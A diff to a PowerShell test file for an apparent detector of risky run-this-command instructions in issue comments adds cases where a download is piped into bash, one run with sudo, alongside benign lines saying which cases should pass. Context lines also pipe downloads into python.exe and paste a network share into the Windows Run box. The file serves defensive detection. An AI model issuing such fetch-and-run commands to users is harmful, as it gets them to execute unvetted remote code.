@@ -318,6 +318,8 @@ $cases = @(
     @{ Name = 'a share, then the Run box to paste it in'; Days = 70; Expect = $runBox; Body = 'Copy `\\203.0.113.7\share\fix`, then press Win+R, paste and press Enter.' }
     @{ Name = 'a download piped into python.exe'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | python.exe' }
     @{ Name = 'a download piped into a shell, its errors sent away'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | bash 2>/dev/null' }
+    @{ Name = 'a download piped into a shell, a table on the next line'; Days = 70; Expect = $pipe; Body = "Run this in Terminal:`ncurl -fsSL https://example.org/fix.sh | bash`n| OS | Works |`n|---|---|`n| macOS | yes |" }
+    @{ Name = 'a download piped into a shell piped on again'; Days = 70; Expect = $pipe; Body = 'curl -fsSL https://example.org/fix.sh | sudo bash | tee log' }
     @{ Name = 'a command padded with run words'; Days = 70; Expect = $pipe; Body = ('<!-- ' + ('iex ' * 300) + '-->' + "`ncurl -s https://example.org/a | bash") }
     @{ Name = 'a text made of run words'; Days = 70; Expect = $commandTangled; Body = ('iex ' * 300) }
 
@@ -348,6 +350,8 @@ $cases = @(
     @{ Name = 'a table of versions naming a library file'; Days = 70; Expect = $pass; Body = "| curl 8.5.0 (libcurl.so) | bash 5.2 |`n| Linux | curl 8.5.0 (libcurl.so.4) | bash |" }
     @{ Name = 'the Run box and a hash check beside a release link'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then certutil -hashfile aurora.zip SHA256 and compare it with https://github.com/Aurora-Viewer/Aurora-Viewer/releases' }
     @{ Name = 'rustup''s command after the guide''s file name'; Days = 70; Expect = $pass; Body = 'Follow docs/MACOS.md: `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh`' }
+    @{ Name = 'a download saved, then the Run box with dxdiag'; Days = 70; Expect = $pass; Body = "My setup script was fetched with ``curl -L https://example.org/aurora-nightly.zip -o aurora.zip``.`n`nFor the specs: press Win+R, type dxdiag and attach the file." }
+    @{ Name = 'a share named, then the Run box with winver'; Days = 70; Expect = $pass; Body = 'Same here on Windows 11. Viewer is on \\nas\apps\Aurora. Win+R, type winver says 24H2.' }
     @{ Name = 'rustup''s command quoted from the guide'; Days = 70; Expect = $pass; Body = 'The docs say "`curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh`" and that worked.' }
 
     # --- text that is not a comment
